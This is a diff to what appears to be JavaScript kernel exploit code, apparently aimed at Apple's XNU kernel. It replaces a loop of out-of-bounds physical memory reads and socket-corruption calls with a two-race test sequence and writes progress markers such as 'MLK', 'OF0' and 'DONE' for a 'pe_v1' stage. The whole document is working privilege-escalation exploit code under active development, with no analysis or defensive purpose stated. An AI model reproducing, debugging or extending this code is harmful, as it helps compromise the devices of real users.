@@ -1421,38 +1421,15 @@
       uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n); // "MLK\0\0\0\0\0"
       surface_mlock(search_mapping_address, search_mapping_size);
       uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n); // "SCN\0\0\0\0\0"
+      // Test: two VFS races without find_and_corrupt_socket
       let seeking_offset = 0n;
-      let fac_result = -1n;
-      seeking_offset = 0x0n;
-      kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-      fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
+      kr = physical_oob_read_mo(memory_object, 0n, oob_size, oob_offset, read_buffer);
+      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000000n); // "OF0" — first race done
+      kr = physical_oob_read_mo(memory_object, 0x4000n, oob_size, oob_offset, read_buffer);
+      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000001n); // "OF1" — second race done
+      let fac_result = find_and_corrupt_socket(memory_object, 0n, read_buffer, write_buffer, target_inp_gencnt_list, false);
+      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000002n); // "OF2" — find done
       uwrite64(_marker_surface + 0x3F68n, fac_result);
-      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000000n); // "OF0"
-      seeking_offset = 0x4000n;
-      kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-      fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
-      uwrite64(_marker_surface + 0x3F68n, fac_result);
-      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000001n); // "OF1"
-      seeking_offset = 0x8000n;
-      kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-      fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
-      uwrite64(_marker_surface + 0x3F68n, fac_result);
-      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000002n); // "OF2"
-      seeking_offset = 0xc000n;
-      kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-      fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
-      uwrite64(_marker_surface + 0x3F68n, fac_result);
-      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000003n); // "OF3"
-      seeking_offset = 0x10000n;
-      kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-      fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
-      uwrite64(_marker_surface + 0x3F68n, fac_result);
-      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000004n); // "OF4"
-      seeking_offset = 0x14000n;
-      kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-      fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
-      uwrite64(_marker_surface + 0x3F68n, fac_result);
-      uwrite64(_marker_surface + 0x3F08n, 0x4f46300000000005n); // "OF5"
       uwrite64(_marker_surface + 0x3F08n, 0x524c534500000000n); // "RLSE\0\0\0\0"
       // Skip sockets_release — mach_port_deallocate can hang after VFS race
       uwrite64(_marker_surface + 0x3F08n, 0x444f4e4500000000n); // "DONE\0\0\0\0" — pe_v1 complete
